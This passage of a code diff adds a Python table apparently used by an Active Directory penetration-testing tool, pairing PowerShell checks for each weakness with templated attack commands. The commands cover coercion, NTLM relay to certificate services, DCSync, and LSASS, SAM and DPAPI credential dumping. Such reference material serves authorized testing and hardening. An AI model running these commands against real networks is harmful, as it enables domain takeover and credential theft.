+                    "coercion prerequisite). On domain controllers and servers that do not print, "
+                    "the spooler should be disabled."
+                ),
+                (
+                    "Get-Service Spooler\n"
+                    "Get-CimInstance Win32_Service -Filter \"Name='Spooler'\" |\n"
+                    "  Select-Object Name, State, StartMode"
+                ),
+            ),
+            _vl(
+                (
+                    "Enumerate whether the target still exposes the spooler coercion method (dry "
+                    "run, no relay)"
+                ),
+                "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Coerce the target's Print Spooler to authenticate to your listener.",
+                (
+                    "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip> "
+                    "--filter-method-name RpcRemoteFindFirstPrinterChangeNotification"
+                ),
+            ),
+            _xl(
+                "The same coercion with the standalone proof of concept.",
+                "printerbug.py '{domain}/<user>:<password>@{target_hostname}' <attacker_ip>",
+            ),
+            _xl(
+                "Pair with a relay (e.g. to ADCS web enrollment, ESC8)",
+                (
+                    "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs "
+                    "--template DomainController"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Ms Rprn",
+                "url": "https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/ms-rprn",
+            },
+        ),
+    },
+    "dfscoerce": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the DFS Namespace service is present on the target (the coercion "
+                    "surface) and that relay mitigations are enforced. The DFSNM interface cannot "
+                    "simply be disabled on a DC, so the defence is to block the relay, not the "
+                    "coercion."
+                ),
+                (
+                    "Get-Service Dfs\n"
+                    "Get-SmbServerConfiguration | Select-Object RequireSecuritySignature"
+                ),
+            ),
+            _vl(
+                (
+                    "Enumerate whether the target still exposes the DFSNM coercion methods (dry "
+                    "run, no relay)"
+                ),
+                "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Coerce the target over MS-DFSNM to authenticate to your listener.",
+                (
+                    "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip> "
+                    "--filter-method-name NetrDfs"
+                ),
+            ),
+            _xl(
+                "The same coercion with the standalone proof of concept.",
+                "dfscoerce.py -u <user> -p <password> -d {domain} <attacker_ip> {target_hostname}",
+            ),
+            _xl(
+                "Pair with a relay (e.g. to ADCS web enrollment, ESC8)",
+                (
+                    "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs "
+                    "--template DomainController"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Ms Dfsnm",
+                "url": "https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/ms-dfsnm",
+            },
+        ),
+    },
+    "coerceandrelayntlmtoadcs": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm both halves of the attack, the relay-able enrollment endpoint on the "
+                    "CA and the reachable coercion surface. On the CA, check for web enrollment "
+                    "served over plain HTTP."
+                ),
+                (
+                    "Get-WindowsFeature ADCS-Web-Enrollment, ADCS-Enroll-Web-Svc\n"
+                    "Get-WebBinding | Where-Object { $_.protocol -eq 'http' }"
+                ),
+            ),
+            _vw(
+                (
+                    "For the relay defence, confirm SMB signing and LDAP channel binding are "
+                    "enforced."
+                ),
+                "Get-SmbServerConfiguration | Select-Object RequireSecuritySignature",
+            ),
+            _vl(
+                (
+                    "Enumerate the CA enrollment endpoints and the target's coercion methods "
+                    "(read-only, no relay completed)"
+                ),
+                (
+                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                    "-stdout\n"
+                    "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "1) Start the relay to the CA's enrollment endpoint, requesting a DC template.",
+                (
+                    "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs "
+                    "--template DomainController"
+                ),
+            ),
+            _xl(
+                "2) Coerce the target (any of EFSRPC / RPRN / DFSNM) to auth to the relay.",
+                "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip>",
+            ),
+            _xl(
+                "3) Authenticate with the issued certificate to recover a TGT / NT hash.",
+                "certipy auth -pfx dc.pfx -dc-ip {dc_ip}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Unsigned Endpoints",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/unsigned-endpoints",
+            },
+        ),
+    },
+    "zerologon": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the domain controllers have the CVE-2020-1472 patch and are in "
+                    "enforcement mode. Check the patch level and that Netlogon secure-channel "
+                    "enforcement is on."
+                ),
+                (
+                    "Get-HotFix | Where-Object { $_.HotFixID -in "
+                    "'KB4557222','KB4565349','KB4565351' }\n"
+                    "Get-ItemProperty "
+                    "'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Netlogon\\Parameters' -Name "
+                    "FullSecureChannelProtection -ErrorAction SilentlyContinue"
+                ),
+            ),
+            _vl(
+                (
+                    "Run the non-destructive Zerologon check (it does NOT change the machine "
+                    "password)"
+                ),
+                "nxc smb {target_hostname} -u '' -p '' -M zerologon",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Non-destructive detection only (does NOT reset the password)",
+                "nxc smb {target_hostname} -u '' -p '' -M zerologon",
+            ),
+            _xl(
+                (
+                    "The same check with the standalone checker. Weaponised exploitation resets the DC "
+                    "machine password and is destructive; coordinate with the client before running any "
+                    "such tool."
+                ),
+                "zerologon_tester.py <dc_netbios_name> {target_hostname}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Zerologon",
+                "url": "https://www.thehacker.recipes/ad/movement/netlogon/zerologon",
+            },
+        ),
+    },
+    "nopac": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the patch is present and the machine-account quota is not wide open. "
+                    "Check the two CVE patches and the quota. A quota of 0 removes the "
+                    "account-creation prerequisite."
+                ),
+                (
+                    "Get-HotFix | Where-Object { $_.InstalledOn -ge (Get-Date '2021-11-09') }\n"
+                    "Get-ADObject -Identity (Get-ADDomain).DistinguishedName -Properties "
+                    "ms-DS-MachineAccountQuota | Select-Object ms-DS-MachineAccountQuota"
+                ),
+            ),
+            _vl(
+                "Read the machine-account quota (the noPac prerequisite) without exploiting.",
+                "nxc ldap {dc_ip} -u <user> -p <password> -M maq",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Detect the MachineAccountQuota and patch prerequisites (non-destructive)",
+                "nxc ldap {dc_ip} -u <user> -p <password> -M maq",
+            ),
+            _xl(
+                (
+                    "Weaponised exploitation (creates + renames + deletes a machine account; "
+                    "coordinate with the client first)"
+                ),
+                (
+                    "impacket-getST -spn 'cifs/{target_hostname}' -impersonate administrator "
+                    "-dc-ip {dc_ip} '{domain}/<new_machine>$:<machine_pass>'"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Samaccountname Spoofing",
+                "url": "https://www.thehacker.recipes/ad/movement/kerberos/samaccountname-spoofing",
+            },
+        ),
+    },
+    "ms17-010": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the MS17-010 patch is installed and, more decisively, that SMBv1 is "
+                    "disabled (removing the vulnerable protocol entirely)"
+                ),
+                (
+                    "Get-HotFix -Id KB4013389 -ErrorAction SilentlyContinue\n"
+                    "Get-WindowsOptionalFeature -Online -FeatureName SMB1Protocol |\n"
+                    "  Select-Object FeatureName, State\n"
+                    "Get-SmbServerConfiguration | Select-Object EnableSMB1Protocol"
+                ),
+            ),
+            _vl(
+                "Run the non-destructive EternalBlue check (no exploitation)",
+                "nmap -p445 --script smb-vuln-ms17-010 {target_hostname}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Non-destructive detection of the SMBv1 vulnerability.",
+                "nxc smb {target_hostname} -u '' -p '' -M ms17-010",
+            ),
+            _xl(
+                (
+                    "The same detection with the nmap script, which stops short of exploitation. "
+                    "Weaponised exploitation risks crashing the target (kernel memory corruption), "
+                    "so coordinate with the client before running any exploit."
+                ),
+                "nmap -p445 --script smb-vuln-ms17-010 {target_hostname}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: SMB",
+                "url": "https://www.thehacker.recipes/ad/movement/smb",
+            },
+        ),
+    },
+    "printnightmare": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the spooler is disabled where possible, the CVE-2021-34527 patch is "
+                    "applied, and the point-and-print hardening is set."
+                ),
+                (
+                    "Get-Service Spooler | Select-Object Name, Status, StartType\n"
+                    "Get-HotFix | Where-Object { $_.InstalledOn -ge (Get-Date '2021-07-06') }\n"
+                    "Get-ItemProperty 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows "
+                    "NT\\Printers\\PointAndPrint' -ErrorAction SilentlyContinue"
+                ),
+            ),
+            _vl(
+                (
+                    "Non-destructive check that the target still exposes the spooler interface (no "
+                    "exploitation)"
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -M spooler",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Non-destructive check that the spooler is running and remotely reachable.",
+                "nxc smb {target_hostname} -u <user> -p <password> -M spooler",
+            ),
+            _xl(
+                (
+                    "Confirm the print system RPC interface (MS-RPRN) is exposed on the target. "
+                    "Weaponised exploitation loads a driver into a SYSTEM service and is "
+                    "disruptive; coordinate with the client before running any exploit."
+                ),
+                (
+                    "rpcdump.py '{domain}/<user>:<password>@{target_hostname}' | grep -i "
+                    "'MS-RPRN\\|spoolss'"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Print Spooler Service",
+                "url": "https://www.thehacker.recipes/ad/movement/print-spooler-service",
+            },
+        ),
+    },
+    "adminto": {
+        "verify": (
+            _vw(
+                (
+                    "List the local Administrators group on {target} and expand nested domain "
+                    "groups to see who is effectively an admin."
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                    "Get-LocalGroupMember -Group 'Administrators' }"
+                ),
+            ),
+            _vw(
+                "Trace a domain group that is nested into local Administrators via GPO.",
+                (
+                    "Get-ADGroupMember -Identity '{source_group}' -Recursive |\n"
+                    "  Select-Object name, objectClass"
+                ),
+            ),
+            _vl(
+                (
+                    "Confirm the admin relationship without dumping anything: the 'Pwn3d!' marker "
+                    "is printed only when the account is a local administrator."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Prove local admin by executing a command over WMI, the quieter transport "
+                    "(it logs Event 4688)."
+                ),
+                "impacket-wmiexec -k -no-pass {domain}/<user>@{target_hostname}",
+            ),
+            _xl(
+                "The same proof through an SCM service, which runs as SYSTEM and is louder (it logs Event 7045).",
+                "impacket-psexec {domain}/<user>:<password>@{target_hostname}",
+            ),
+            _xl(
+                (
+                    "Confirm admin + harvest secrets from a low-noise probe. A 'Pwn3d!' marker == "
+                    "local admin."
+                ),
+                (
+                    "nxc smb {target_hostname} -u <user> -p <password> -d {domain}\n"
+                    "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --sam --lsa"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Lateral Movement",
+                "url": "https://www.thehacker.recipes/ad/movement/lateral-movement",
+            },
+        ),
+    },
+    "canrdp": {
+        "verify": (
+            _vw(
+                (
+                    "List who may log on via RDP: the local Remote Desktop Users group plus anyone "
+                    "in local Administrators."
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                    "Get-LocalGroupMember -Group 'Remote Desktop Users' }"
+                ),
+            ),
+            _vw(
+                "Confirm the RDP service is enabled and check whether NLA is required.",
+                (
+                    "Get-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\Terminal Server' "
+                    "-Name fDenyTSConnections"
+                ),
+            ),
+            _vl(
+                (
+                    "Non-destructive check that the account is permitted an interactive RDP logon "
+                    "(no session opened)"
+                ),
+                "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Confirm RDP is reachable and the account can log on interactively. 'Pwn3d!' "
+                    "== interactive logon allowed."
+                ),
+                "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+            _xl(
+                "Open the session from a Linux vantage.",
+                "xfreerdp /v:{target_hostname} /u:<user> /p:<password> /d:{domain} /cert:ignore",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Lateral Movement",
+                "url": "https://www.thehacker.recipes/ad/movement/lateral-movement",
+            },
+        ),
+    },
+    "canpsremote": {
+        "verify": (
+            _vw(
+                (
+                    "List who may connect over WinRM: the local Remote Management Users group plus "
+                    "local Administrators."
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                    "Get-LocalGroupMember -Group 'Remote Management Users' }"
+                ),
+            ),
+            _vw(
+                "Confirm the WinRM service is listening and inspect the endpoint ACL.",
+                (
+                    "Test-WSMan -ComputerName {target_hostname}\n"
+                    "Get-PSSessionConfiguration -Name Microsoft.PowerShell | Select-Object "
+                    "-ExpandProperty Permission"
+                ),
+            ),
+            _vl(
+                (
+                    "Non-destructive check that the account is permitted a WinRM session (no "
+                    "command run)"
+                ),
+                "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Confirm WinRM access and command execution. 'Pwn3d!' == remote exec allowed.",
+                (
+                    "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}\n"
+                    "nxc winrm {target_hostname} -u <user> -p <password> -d {domain} -x 'whoami "
+                    "/all'"
+                ),
+            ),
+            _xl(
+                "Open an interactive remote shell instead.",
+                "evil-winrm -i {target_hostname} -u <user> -p <password>",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Lateral Movement",
+                "url": "https://www.thehacker.recipes/ad/movement/lateral-movement",
+            },
+        ),
+    },
+    "executedcom": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the account is a local admin (the prerequisite) and inspect the DCOM "
+                    "launch/activation ACL on the target."
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                    "Get-LocalGroupMember -Group 'Administrators' }"
+                ),
+            ),
+            _vw(
+                (
+                    "Review DCOM defaults and per-AppID permissions with the DCOM Config UI. "
+                    "Component Services > Computers > My Computer > COM Security."
+                ),
+                "dcomcnfg",
+            ),
+            _vl(
+                (
+                    "Confirm remote code-execution reach over the target (admin marker), "
+                    "read-only. 'Pwn3d!' == exec-capable."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Execute a command through a DCOM object on the target (admin required)",
+                (
+                    "impacket-dcomexec -object MMC20 {domain}/<user>:<password>@{target_hostname} "
+                    "'whoami'"
+                ),
+            ),
+            _xl(
+                "The same execution through the ShellWindows object, authenticating with Kerberos.",
+                (
+                    "impacket-dcomexec -object ShellWindows -k -no-pass "
+                    "{domain}/<user>@{target_hostname} 'whoami'"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: DCOM",
+                "url": "https://www.thehacker.recipes/ad/movement/dcom",
+            },
+        ),
+    },
+    "hassession": {
+        "verify": (
+            _vw(
+                (
+                    "List the interactive sessions on the host to confirm a higher-tier account is "
+                    "logged on."
+                ),
+                "Invoke-Command -ComputerName {source_hostname} -ScriptBlock { query user }",
+            ),
+            _vw(
+                "Alternatively, enumerate the logon sessions and their principals.",
+                (
+                    "Get-CimInstance -ClassName Win32_LoggedOnUser -ComputerName {source_hostname} "
+                    "|\n"
+                    "  Select-Object Antecedent"
+                ),
+            ),
+            _vl(
+                "Read-only enumeration of who is currently logged on to the host.",
+                "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Enumerate active sessions to find which privileged user is logged on.",
+                "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
+            ),
+            _xl(
+                (
+                    "With admin on the host, register a task under that user's session to "
+                    "impersonate them (Task Scheduler RPC over SMB)"
+                ),
+                "impacket-atexec -k -no-pass {domain}/<user>@{source_hostname} 'whoami'",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Impersonation",
+                "url": "https://www.thehacker.recipes/ad/movement/impersonation",
+            },
+        ),
+    },
+    "scheduledtask": {
+        "verify": (
+            _vw(
+                (
+                    "Inspect scheduled tasks on the host and the principal each runs as: a task "
+                    "bound to a user session that no admin created is suspicious."
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                    "Get-ScheduledTask | Select-Object TaskName, "
+                    "@{n='RunAs';e={$_.Principal.UserId}} }"
+                ),
+            ),
+            _vw(
+                "Confirm who is logged on (the impersonation target)",
+                "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { query user }",
+            ),
+            _vl(
+                (
+                    "Read-only enumeration of logged-on users (the impersonation targets) on the "
+                    "host."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Register + run a task under the target host (Task Scheduler RPC over SMB) "
+                    "(or, to impersonate a specific logged-on user's session, schtasks the task "
+                    "with that session's principal once admin is established)"
+                ),
+                "impacket-atexec -k -no-pass {domain}/<user>@{target_hostname} 'whoami'",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Impersonation",
+                "url": "https://www.thehacker.recipes/ad/movement/impersonation",
+            },
+        ),
+    },
+    "getchanges": {
+        "verify": (
+            _vw(
+                (
+                    "Read the domain head's ACL and list every principal granted the Get-Changes "
+                    "replication right: only DCs/DA/EA should appear. (GUID 1131f6aa-... = "
+                    "DS-Replication-Get-Changes)"
+                ),
+                (
+                    "(Get-Acl \"AD:$((Get-ADDomain).DistinguishedName)\").Access |\n"
+                    "  Where-Object { $_.ObjectType -eq '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2' } |\n"
+                    "  Select-Object IdentityReference, ActiveDirectoryRights"
+                ),
+            ),
+            _vl(
+                (
+                    "Enumerate who holds the replication rights over the domain object (read-only "
+                    "ACL analysis)"
+                ),
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{domain_dn} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "With the replication rights, replicate a specific account's secrets.",
+                (
+                    "impacket-secretsdump -k -no-pass -just-dc-user <target-account> "
+                    "{domain}/<user>@<dc_fqdn>"
+                ),
+            ),
+            _xl(
+                "Replicate the whole directory instead of one account.",
+                "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dcsync",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync",
+            },
+        ),
+    },
+    "getchangesall": {
+        "verify": (
+            _vw(
+                (
+                    "List principals granted the Get-Changes-All replication right on the domain "
+                    "head: only DCs/DA/EA should appear. (GUID 1131f6ad-... = "
+                    "DS-Replication-Get-Changes-All)"
+                ),
+                (
+                    "(Get-Acl \"AD:$((Get-ADDomain).DistinguishedName)\").Access |\n"
+                    "  Where-Object { $_.ObjectType -eq '1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } |\n"
+                    "  Select-Object IdentityReference, ActiveDirectoryRights"
+                ),
+            ),
+            _vl(
+                (
+                    "Enumerate who holds the Get-Changes-All right over the domain object "
+                    "(read-only ACL analysis)"
+                ),
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{domain_dn} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Full DCSync of the directory (both rights present)",
+                "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}",
+            ),
+            _xl(
+                "(target only krbtgt for a Golden Ticket key)",
+                (
+                    "impacket-secretsdump -k -no-pass -just-dc-user krbtgt "
+                    "{domain}/<user>@<dc_fqdn>"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dcsync",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync",
+            },
+        ),
+    },
+    "getchangesinfilteredset": {
+        "verify": (
+            _vw(
+                (
+                    "List who holds the Get-Changes-In-Filtered-Set right on the domain head: only "
+                    "Domain Controllers should. (GUID 89e95b76-... = "
+                    "DS-Replication-Get-Changes-In-Filtered-Set)"
+                ),
+                (
+                    "(Get-Acl \"AD:$((Get-ADDomain).DistinguishedName)\").Access |\n"
+                    "  Where-Object { $_.ObjectType -eq '89e95b76-444d-4c62-991a-0facbeda640c' } |\n"
+                    "  Select-Object IdentityReference, ActiveDirectoryRights"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only ACL analysis of who holds the filtered-set replication right over "
+                    "the domain object."
+                ),
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{domain_dn} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "With all replication rights, a directory dump can also return the "
+                    "filtered-set attributes (e.g. LAPS) alongside account hashes. (LAPS password "
+                    "attribute is exposed to the same replication reach)"
+                ),
+                "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dcsync",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync",
+            },
+        ),
+    },
+    "dumplsa": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the account is a local admin (the prerequisite) and inspect which "
+                    "services run as a domain account (whose passwords are stored as LSA secrets)"
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-CimInstance "
+                    "Win32_Service | Where-Object { $_.StartName -like '*\\\\*' } |\n"
+                    "  Select-Object Name, StartName }"
+                ),
+            ),
+            _vl(
+                (
+                    "Confirm admin reach over the host (read-only marker, no dump) 'Pwn3d!' == "
+                    "LSA-dump-capable."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Read LSA secrets remotely (recovers service-account + machine-account keys)",
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --lsa",
+            ),
+            _xl(
+                "The same remote read, authenticating with Kerberos only.",
+                "impacket-secretsdump -k -no-pass {domain}/<user>@<target-fqdn>",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: SAM And LSA Secrets",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/sam-and-lsa-secrets",
+            },
+        ),
+    },
+    "dumpsam": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the account is a local admin (the prerequisite) and check whether the "
+                    "host's local administrator password is managed and unique."
+                ),
+                (
+                    "Get-LapsADPassword -Identity {target_identity} -AsPlainText\n"
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalUser |\n"
+                    "  Select-Object Name, Enabled, PasswordLastSet }"
+                ),
+            ),
+            _vl(
+                (
+                    "Confirm admin reach over the host (read-only marker, no dump) 'Pwn3d!' == "
+                    "SAM-dump-capable."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Read the SAM + SYSTEM hives remotely and parse local hashes.",
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --sam",
+            ),
+            _xl(
+                "The same remote read, authenticating with Kerberos only.",
+                "impacket-secretsdump -k -no-pass {domain}/<user>@<target-fqdn>",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: SAM And LSA Secrets",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/sam-and-lsa-secrets",
+            },
+        ),
+    },
+    "dumplsass": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the account is a local admin (the prerequisite) and check whether "
+                    "LSASS is protected (RunAsPPL) and Credential Guard is enabled: both harden "
+                    "this path."
+                ),
+                (
+                    "Get-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\Lsa' -Name RunAsPPL "
+                    "-ErrorAction SilentlyContinue\n"
+                    "Get-CimInstance -ClassName Win32_DeviceGuard -Namespace "
+                    "root\\Microsoft\\Windows\\DeviceGuard"
+                ),
+            ),
+            _vl(
+                (
+                    "Confirm admin reach over the host (read-only marker, no dump) 'Pwn3d!' == "
+                    "LSASS-dump-capable."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Dump LSASS and parse credentials remotely (SYSTEM required) (or, obtain a "
+                    "dump and parse offline with an LSASS parser)"
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain} -M lsassy",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Lsass",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/lsass",
+            },
+        ),
+    },
+    "dumpdpapi": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the account is a local admin (the prerequisite) and locate the DPAPI "
+                    "master keys and credential blobs in a user profile. The domain DPAPI backup "
+                    "key lives on the DC and is DA-protected."
+                ),
+                (
+                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-ChildItem "
+                    "\"$env:APPDATA\\Microsoft\\Protect\" -Recurse -Force }"
+                ),
+            ),
+            _vl(
+                (
+                    "Confirm admin reach over the host holding the profile (read-only marker, no "
+                    "decryption) 'Pwn3d!' == DPAPI-reachable."
+                ),
+                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Recover the domain DPAPI backup key (needs DA-level rights on the DC)",
+                "impacket-dpapi backupkeys -t {domain}/<user>:<password>@{dc_ip} --export",
+            ),
+            _xl(
+                "Decrypt a user's master key, then a credential/vault blob.",
+                (
+                    "impacket-dpapi masterkey -file <masterkey_file> -pvk <backupkey.pvk>\n"
+                    "impacket-dpapi credential -file <credential_blob> -key <decrypted_masterkey>"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dpapi",
+                "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/dpapi",
+            },
+        ),
+    },
+    "synclapspassword": {
+        "verify": (
+            _vw(
+                (
+                    "List which principals can READ the LAPS password attribute on the computer "
+                    "object: only sanctioned admins should."
+                ),
+                (
+                    "(Get-Acl \"AD:$((Get-ADComputer {target_identity}).DistinguishedName)\").Access "
+                    "|\n"
+                    "  Where-Object { $_.ActiveDirectoryRights -match 'ReadProperty' } |\n"
+                    "  Select-Object IdentityReference, ActiveDirectoryRights, ObjectType"
+                ),
+            ),
+            _vw(
+                "Confirm the attribute is populated on the computer object.",
+                "Get-ADComputer {target_identity} -Properties ms-Mcs-AdmPwd, msLAPS-Password",
+            ),
+            _vl(
+                (
+                    "Read-only enumeration of who can read the LAPS attribute (no password "
+                    "retrieved)"
+                ),
+                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Read the LAPS local-admin password from the computer object (legacy LAPS)",
+                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
+            ),
+            _xl(
+                "The same read as a direct query of the ms-Mcs-AdmPwd attribute.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{target_identity} --attr ms-Mcs-AdmPwd"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Read LAPS Password",
+                "url": "https://www.thehacker.recipes/ad/movement/dacl/read-laps-password",
+            },
+        ),
+    },
+    "kerberoskeylist": {
+        "verify": (
+            _vw(
+                (
+                    "Inspect the RODC's password-replication policy: which accounts' secrets the "
+                    "RODC is allowed to cache is what bounds this attack."
+                ),
+                "Get-ADDomainControllerPasswordReplicationPolicy -Identity <RODC> -Allowed",
+            ),
+            _vw(
+                "Confirm the per-RODC krbtgt account and its key material.",
+                "Get-ADUser -Filter 'name -like \"krbtgt_*\"' -Properties msDS-KrbTgtLinkBl",
+            ),
+            _vl(
+                "Read-only enumeration of the RODC krbtgt accounts (no ticket forged)",
+                (
+                    "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --query "
+                    "'(name=krbtgt_*)' 'name'"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "With a forged RODC golden ticket in the ccache, request the Key List data (NT "
+                    "hash) for a target account from a writable DC. (the RODC-scoped ticket must "
+                    "already be present, e.g. KRB5CCNAME set)"
+                ),
+                "impacket-getST -k -no-pass -key-list {domain}/{target_identity}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Kerberos Key List Attack",
+                "url": "https://www.thehacker.recipes/ad/movement/kerberos/kerberos-key-list-attack",
+            },
+        ),
+    },
+    "owns": {
+        "verify": (
+            _vw(
+                (
+                    "Read the owner of the object's security descriptor: an unexpected owner is "
+                    "the finding."
+                ),
+                (
+                    "{target_dn_resolution}\n"
+                    "(Get-Acl \"AD:$dn\").Owner"
+                ),
+            ),
+            _vw(
+                "Read the same owner from the object's nTSecurityDescriptor attribute.",
+                (
+                    "Get-ADObject -Identity $dn -Properties nTSecurityDescriptor |\n"
+                    "  ForEach-Object { $_.nTSecurityDescriptor.Owner }"
+                ),
+            ),
